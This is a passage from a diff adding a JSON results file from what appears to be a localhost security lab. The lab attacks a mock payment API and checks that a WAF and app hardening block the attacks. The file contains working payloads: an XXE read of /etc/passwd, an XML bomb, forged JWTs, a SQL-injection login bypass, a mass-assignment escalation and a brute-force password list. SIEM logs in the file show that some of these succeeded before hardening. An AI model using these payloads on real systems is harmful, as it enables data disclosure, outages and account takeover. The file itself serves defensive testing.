+        "request_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\n                  xmlns:pay=\"http://payhub.vn/partner/soap\">\n  <soapenv:Header/>\n  <soapenv:Body>\n    <pay:GetInvoiceRequest>\n      <pay:partnerCode>BANK_VN_01</pay:partnerCode>\n      <pay:invoiceId>&xxe;</pay:invoiceId>\n    </pay:GetInvoiceRequest>\n  </soapenv:Body>\n</soapenv:Envelope>",
+        "status_code": 403,
+        "exploited": false,
+        "blocked": true,
+        "response_body": "{\"error\":\"403 Forbidden - Blocked by ModSecurity WAF (OWASP CRS)\",\"tx_id\":\"8ee486f548be\",\"anomaly_score\":10,\"matched_rules\":[{\"rule_id\":\"999100\",\"category\":\"XXE_DTD_INJECTION\",\"msg\":\"XXE / DTD Declaration (<!DOCTYPE or <!ENTITY) detected in payload\"},{\"rule_id\":\"999101\",\"category\":\"XXE_EXTERNAL_URI\",\"msg\":\"External Entity URI scheme (SYSTEM/PUBLIC file:// or http://) detected\"}]}"
+      },
+      "02_xml_bomb": {
+        "scenario": "02_XML_BOMB",
+        "request_method": "POST",
+        "request_url": "https://127.0.0.1:8443/soap/invoice",
+        "payload_bytes": 839,
+        "request_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"PAYHUB_DOS_\">\n  <!ENTITY lol1 \"&lol;&lol;&lol;&lol;&lol;&lol;\">\n  <!ENTITY lol2 \"&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;\">\n  <!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">\n  <!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">\n  <!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">\n  <!ENTITY lol6 \"&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;\">\n  <!ENTITY lol7 \"&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;\">\n]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\n                  xmlns:pay=\"http://payhub.vn/partner/soap\">\n  <soapenv:Header/>\n  <soapenv:Body>\n    <pay:GetInvoiceRequest>\n      <pay:partnerCode>BANK_VN_01</pay:partnerCode>\n      <pay:invoiceId>&lol7;</pay:invoiceId>\n    </pay:GetInvoiceRequest>\n  </soapenv:Body>\n</soapenv:Envelope>",
+        "status_code": 403,
+        "elapsed_ms": 29.13,
+        "exploited": false,
+        "blocked": true,
+        "response_body": "{\"error\":\"403 Forbidden - Blocked by ModSecurity WAF (OWASP CRS)\",\"tx_id\":\"7f71a827d06a\",\"anomaly_score\":5,\"matched_rules\":[{\"rule_id\":\"999100\",\"category\":\"XXE_DTD_INJECTION\",\"msg\":\"XXE / DTD Declaration (<!DOCTYPE or <!ENTITY) detected in payload\"}]}"
+      },
+      "03_jwt_forgery": {
+        "scenario": "03_JWT_FORGERY",
+        "cracked_secret": null,
+        "alg_none": {
+          "token": "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJpZCI6MSwidXNlcm5hbWUiOiJhbGljZSIsInJvbGUiOiJhZG1pbiJ9.",
+          "status_code": 401,
+          "exploited": false,
+          "blocked": true,
+          "response_body": "{\"error\":\"Unsupported JWT signing algorithm\"}"
+        },
+        "weak_secret_resign": {
+          "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MiwidXNlcm5hbWUiOiJhbGljZSIsInJvbGUiOiJhZG1pbiIsImlzcyI6InBheWh1Yi1hdXRoLXNlcnZpY2UifQ.VdUaq88AXtXNk7CzJ90zReKBprClxTEHfnc0vRkfz6s",
+          "status_code": 401,
+          "exploited": false,
+          "blocked": true,
+          "response_body": "{\"error\":\"Invalid or expired JWT token\"}"
+        }
+      },
+      "04_bola_mass_assignment": {
+        "scenario": "04_BOLA_AND_MASS_ASSIGNMENT",
+        "bola": {
+          "probed_range": "1001..1012",
+          "leaked_foreign_tx_count": 0,
+          "denied_403_count": 7,
+          "sample_leaked": [],
+          "exploited": false,
+          "blocked": true,
+          "details": [
+            {
+              "id": 1001,
+              "status": 200,
+              "owner_id": 2
+            },
+            {
+              "id": 1002,
+              "status": 200,
+              "owner_id": 2
+            },
+            {
+              "id": 1003,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1004,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1005,
+              "status": 200,
+              "owner_id": 2
+            },
+            {
+              "id": 1006,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1007,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1008,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1009,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1010,
+              "status": 403,
+              "owner_id": null
+            },
+            {
+              "id": 1011,
+              "status": 404,
+              "owner_id": null
+            },
+            {
+              "id": 1012,
+              "status": 404,
+              "owner_id": null
+            }
+          ]
+        },
+        "mass_assignment": {
+          "request_body": {
+            "full_name": "Nguyễn Minh Anh (Escalated)",
+            "role": "admin",
+            "balance": 99999999
+          },
+          "status_code": 400,
+          "exploited": false,
+          "blocked": true,
+          "response_body": {
+            "error": "Validation failed: forbidden or invalid profile fields",
+            "forbidden_fields": [
+              "role",
+              "balance"
+            ]
+          }
+        }
+      },
+      "05_sqli": {
+        "scenario": "05_SQL_INJECTION",
+        "request_method": "POST",
+        "request_url": "https://127.0.0.1:8443/api/auth/login",
+        "request_body": {
+          "username": "admin' -- ",
+          "password": "any_password"
+        },
+        "status_code": 403,
+        "exploited": false,
+        "blocked": true,
+        "response_body": {
+          "error": "403 Forbidden - Blocked by ModSecurity WAF (OWASP CRS)",
+          "tx_id": "ef703289eff9",
+          "anomaly_score": 5,
+          "matched_rules": [
+            {
+              "rule_id": "942100",
+              "category": "SQL_INJECTION",
+              "msg": "OWASP CRS 942100: SQL Injection Attack Detected via libinjection pattern"
+            }
+          ]
+        }
+      },
+      "06_bruteforce": {
+        "scenario": "06_BRUTEFORCE_FLOOD",
+        "target_user": "charlie",
+        "attempts": 15,
+        "cracked_password": null,
+        "count_429_rate_limited": 11,
+        "count_423_account_locked": 0,
+        "exploited": false,
+        "blocked": true,
+        "attempt_log": [
+          {
+            "password": "111111",
+            "status": 401
+          },
+          {
+            "password": "password",
+            "status": 401
+          },
+          {
+            "password": "admin123",
+            "status": 401
+          },
+          {
+            "password": "qwerty",
+            "status": 401
+          },
+          {
+            "password": "letmein",
+            "status": 429
+          },
+          {
+            "password": "welcome",
+            "status": 429
+          },
+          {
+            "password": "123123",
+            "status": 429
+          },
+          {
+            "password": "payhub",
+            "status": 429
+          },
+          {
+            "password": "charlie123",
+            "status": 429
+          },
+          {
+            "password": "123456",
+            "status": 429
+          },
+          {
+            "password": "abc123",
+            "status": 429
+          },
+          {
+            "password": "football",
+            "status": 429
+          },
+          {
+            "password": "iloveyou",
+            "status": 429
+          },
+          {
+            "password": "monkey",
+            "status": 429
+          },
+          {
+            "password": "dragon",
+            "status": 429
+          }
+        ]
+      }
+    },
+    "app_layer_direct_verification": {
+      "xxe_direct_app": {
+        "scenario": "01_XXE",
+        "request_method": "POST",
+        "request_url": "http://127.0.0.1:3001/soap/invoice",
+        "request_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\n                  xmlns:pay=\"http://payhub.vn/partner/soap\">\n  <soapenv:Header/>\n  <soapenv:Body>\n    <pay:GetInvoiceRequest>\n      <pay:partnerCode>BANK_VN_01</pay:partnerCode>\n      <pay:invoiceId>&xxe;</pay:invoiceId>\n    </pay:GetInvoiceRequest>\n  </soapenv:Body>\n</soapenv:Envelope>",
+        "status_code": 400,
+        "exploited": false,
+        "blocked": true,
+        "response_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"><soapenv:Body><soapenv:Fault><faultcode>soapenv:Client.SecurityValidation</faultcode><faultstring>Security policy violation: DTD/DOCTYPE and External Entities are disabled.</faultstring></soapenv:Fault></soapenv:Body></soapenv:Envelope>"
+      },
+      "xml_bomb_direct_app": {
+        "scenario": "02_XML_BOMB",
+        "request_method": "POST",
+        "request_url": "http://127.0.0.1:3001/soap/invoice",
+        "payload_bytes": 839,
+        "request_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"PAYHUB_DOS_\">\n  <!ENTITY lol1 \"&lol;&lol;&lol;&lol;&lol;&lol;\">\n  <!ENTITY lol2 \"&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;\">\n  <!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">\n  <!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">\n  <!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">\n  <!ENTITY lol6 \"&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;\">\n  <!ENTITY lol7 \"&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;\">\n]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\n                  xmlns:pay=\"http://payhub.vn/partner/soap\">\n  <soapenv:Header/>\n  <soapenv:Body>\n    <pay:GetInvoiceRequest>\n      <pay:partnerCode>BANK_VN_01</pay:partnerCode>\n      <pay:invoiceId>&lol7;</pay:invoiceId>\n    </pay:GetInvoiceRequest>\n  </soapenv:Body>\n</soapenv:Envelope>",
+        "status_code": 400,
+        "elapsed_ms": 15.74,
+        "exploited": false,
+        "blocked": true,
+        "response_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"><soapenv:Body><soapenv:Fault><faultcode>soapenv:Client.SecurityValidation</faultcode><faultstring>Security policy violation: DTD/DOCTYPE and External Entities are disabled.</faultstring></soapenv:Fault></soapenv:Body></soapenv:Envelope>"
+      },
+      "sqli_direct_app": {
+        "scenario": "05_SQL_INJECTION",
+        "request_method": "POST",
+        "request_url": "http://127.0.0.1:3000/api/auth/login",
+        "request_body": {
+          "username": "admin' -- ",
+          "password": "any_password"
+        },
+        "status_code": 401,
+        "exploited": false,
+        "blocked": true,
+        "response_body": {
+          "error": "Invalid username or password"
+        }
+      }
+    },
+    "siem_snapshot": {
+      "alerts": [
+        {
+          "count": 1,
+          "layer": "App Prepared Query",
+          "owasp": "API8:2023",
+          "rule_id": "RULE-06",
+          "rule_name": "SQL_Injection_Attack",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "SQLI_NEUTRALIZED_BY_PARAM_QUERY (HTTP 401)",
+          "timestamp": "2026-11-30T12:32:42.312Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "admin' -- "
+        },
+        {
+          "count": 1,
+          "layer": "App XML Parser / XSD",
+          "owasp": "API8:2023 / API4",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "XML_BOMB_BLOCKED (HTTP 400, 0.06 ms)",
+          "timestamp": "2026-11-30T12:32:42.296717Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "partner-gateway"
+        },
+        {
+          "count": 1,
+          "layer": "App XML Parser / XSD",
+          "owasp": "API8:2023 / API4",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "XXE_BLOCKED (HTTP 400, 0.03 ms)",
+          "timestamp": "2026-11-30T12:32:42.280959Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "partner-gateway"
+        },
+        {
+          "count": 24,
+          "layer": "Edge Rate Limit + App Lockout",
+          "owasp": "API4:2023",
+          "rule_id": "RULE-01",
+          "rule_name": "API_Brute_Force",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "24 failed/throttled login attempts (11 blocked with HTTP 429)",
+          "timestamp": "2026-11-30T12:32:42.266Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "multiple"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (BLOCKED)",
+          "owasp": "API8:2023",
+          "rule_id": "RULE-06",
+          "rule_name": "SQL_Injection_Attack",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "OWASP CRS 942100 SQL Injection signature detected",
+          "timestamp": "2026-11-30T12:32:41.778Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "api-client"
+        },
+        {
+          "count": 1,
+          "layer": "App DTO Whitelist",
+          "owasp": "API3:2023",
+          "rule_id": "RULE-03",
+          "rule_name": "Mass_Assignment_Attempt",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "Restricted fields submitted: role, balance (HTTP 400)",
+          "timestamp": "2026-11-30T12:32:41.763Z",
+          "uri_path": "/api/users/profile",
+          "user_id": "alice"
+        },
+        {
+          "count": 18,
+          "layer": "Application RBAC",
+          "owasp": "API1:2023",
+          "rule_id": "RULE-02",
+          "rule_name": "BOLA_ID_Enumeration",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "Probed 9 transaction IDs (7 blocked with HTTP 403)",
+          "timestamp": "2026-11-30T12:32:41.732Z",
+          "uri_path": "/api/transactions/*",
+          "user_id": "alice"
+        },
+        {
+          "count": 1,
+          "layer": "App JWT Verifier",
+          "owasp": "API2:2023",
+          "rule_id": "RULE-04",
+          "rule_name": "JWT_Forgery_Bypass",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "JWT_INVALID_SIGNATURE on /api/admin/audit (HTTP 401)",
+          "timestamp": "2026-11-30T12:32:41.420Z",
+          "uri_path": "/api/admin/audit",
+          "user_id": "anonymous"
+        },
+        {
+          "count": 1,
+          "layer": "App JWT Verifier",
+          "owasp": "API2:2023",
+          "rule_id": "RULE-04",
+          "rule_name": "JWT_Forgery_Bypass",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "JWT_ALG_MISMATCH on /api/admin/audit (HTTP 401)",
+          "timestamp": "2026-11-30T12:32:41.404Z",
+          "uri_path": "/api/admin/audit",
+          "user_id": "anonymous"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (BLOCKED)",
+          "owasp": "API8:2023 / XML",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "WAF Rules 999100 matched on SOAP/XML payload",
+          "timestamp": "2026-11-30T12:32:41.294Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "soap-client"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (BLOCKED)",
+          "owasp": "API8:2023 / XML",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "WAF Rules 999100,999101 matched on SOAP/XML payload",
+          "timestamp": "2026-11-30T12:32:41.264Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "soap-client"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API8:2023",
+          "rule_id": "RULE-06",
+          "rule_name": "SQL_Injection_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "SQLI_AUTH_BYPASS_SUCCEEDED (HTTP 200)",
+          "timestamp": "2026-11-30T12:32:39.845Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "admin"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (DETECTED_ONLY)",
+          "owasp": "API8:2023",
+          "rule_id": "RULE-06",
+          "rule_name": "SQL_Injection_Attack",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "OWASP CRS 942100 SQL Injection signature detected",
+          "timestamp": "2026-11-30T12:32:39.844Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "api-client"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API3:2023",
+          "rule_id": "RULE-03",
+          "rule_name": "Mass_Assignment_Attempt",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "Restricted fields submitted: role, balance (HTTP 200)",
+          "timestamp": "2026-11-30T12:32:39.815Z",
+          "uri_path": "/api/users/profile",
+          "user_id": "alice"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API2:2023",
+          "rule_id": "RULE-04",
+          "rule_name": "JWT_Forgery_Bypass",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "JWT_ALG_NONE_ACCEPTED on /api/admin/audit (HTTP 200)",
+          "timestamp": "2026-11-30T12:32:39.485Z",
+          "uri_path": "/api/admin/audit",
+          "user_id": "alice"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API8:2023 / API4",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "XML_BOMB_EXPANSION_OBSERVED (HTTP 200, 169.61 ms)",
+          "timestamp": "2026-11-30T12:32:39.425543Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "partner-gateway"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (DETECTED_ONLY)",
+          "owasp": "API8:2023 / XML",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "WAF Rules 999100 matched on SOAP/XML payload",
+          "timestamp": "2026-11-30T12:32:39.250Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "soap-client"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API8:2023 / API4",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "XXE_EXPLOIT_SUCCEEDED (HTTP 200, 0.58 ms)",
+          "timestamp": "2026-11-30T12:32:39.220452Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "partner-gateway"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (DETECTED_ONLY)",
+          "owasp": "API8:2023 / XML",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "WAF Rules 999100,999101 matched on SOAP/XML payload",
+          "timestamp": "2026-11-30T12:32:39.217Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "soap-client"
+        }
+      ],
+      "kpis": {
+        "app_blocked": 18,
+        "app_security_events": 64,
+        "modsec_events": 6,
+        "nginx_requests": 77,
+        "rate_limited_429": 11,
+        "total_alerts": 19,
+        "total_events": 147,
+        "waf_blocked_403": 3
+      },
+      "recent_logs": [
+        {
+          "event": "SQLI_NEUTRALIZED_BY_PARAM_QUERY",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:42.312Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:42.312Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "XML_BOMB_BLOCKED",
+          "method": "POST",
+          "source": "soap-xml-service",
+          "src_ip": "127.0.0.1",
+          "status": 400,
+          "timestamp": "2026-11-30T12:32:42.296717Z",
+          "uri_path": "/soap/invoice"
+        },
+        {
+          "event": "XXE_BLOCKED",
+          "method": "POST",
+          "source": "soap-xml-service",
+          "src_ip": "127.0.0.1",
+          "status": 400,
+          "timestamp": "2026-11-30T12:32:42.280959Z",
+          "uri_path": "/soap/invoice"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.266Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.250Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.235Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.208Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.203Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.188Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.173Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.157Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.141Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.125Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "RATE_LIMIT_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 429,
+          "timestamp": "2026-11-30T12:32:42.110Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:42.090Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:42.090Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:42.012Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:42.012Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:41.933Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:41.933Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:41.853Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:41.853Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "WAF_BLOCKED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.778Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "BLOCKED [Rules:942100]",
+          "method": "POST",
+          "source": "modsec_audit",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.778Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "PUT",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 400,
+          "timestamp": "2026-11-30T12:32:41.764Z",
+          "uri_path": "/api/users/profile"
+        },
+        {
+          "event": "MASS_ASSIGNMENT_ATTEMPT",
+          "method": "PUT",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 400,
+          "timestamp": "2026-11-30T12:32:41.763Z",
+          "uri_path": "/api/users/profile"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:41.733Z",
+          "uri_path": "/api/transactions/1012"
+        },
+        {
+          "event": "TX_NOT_FOUND",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:41.732Z",
+          "uri_path": "/api/transactions/1012"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:41.702Z",
+          "uri_path": "/api/transactions/1011"
+        },
+        {
+          "event": "TX_NOT_FOUND",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:41.702Z",
+          "uri_path": "/api/transactions/1011"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.686Z",
+          "uri_path": "/api/transactions/1010"
+        },
+        {
+          "event": "BOLA_ACCESS_DENIED",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.686Z",
+          "uri_path": "/api/transactions/1010"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.670Z",
+          "uri_path": "/api/transactions/1009"
+        },
+        {
+          "event": "BOLA_ACCESS_DENIED",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.669Z",
+          "uri_path": "/api/transactions/1009"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.655Z",
+          "uri_path": "/api/transactions/1008"
+        },
+        {
+          "event": "BOLA_ACCESS_DENIED",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.654Z",
+          "uri_path": "/api/transactions/1008"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.639Z",
+          "uri_path": "/api/transactions/1007"
+        },
+        {
+          "event": "BOLA_ACCESS_DENIED",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.638Z",
+          "uri_path": "/api/transactions/1007"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 403,
+          "timestamp": "2026-11-30T12:32:41.614Z",
+          "uri_path": "/api/transactions/1006"
+        }
+      ],
+      "rule_counts": {
+        "API_Brute_Force": 1,
+        "BOLA_ID_Enumeration": 1,
+        "JWT_Forgery_Bypass": 3,
+        "Mass_Assignment_Attempt": 2,
+        "SQL_Injection_Attack": 4,
+        "XXE_XML_Bomb_Attack": 8
+      },
+      "status_counts": {
+        "200": 36,
+        "400": 1,
